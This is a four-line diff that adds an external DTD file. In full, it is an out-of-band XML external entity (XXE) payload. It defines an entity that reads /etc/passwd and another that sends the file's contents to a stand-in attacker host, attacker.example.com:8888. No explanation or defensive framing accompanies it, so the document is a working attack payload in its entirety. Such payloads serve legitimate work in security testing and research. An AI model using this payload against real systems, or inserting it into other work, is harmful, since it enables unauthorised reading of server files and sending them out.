@@ -1,0 +1,4 @@
+<!ENTITY % file SYSTEM "file:///etc/passwd">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM &#x27;http://attacker.example.com:8888/exfil?data=&#x25;file;&#x27;>">
+%eval;
+%exfil;
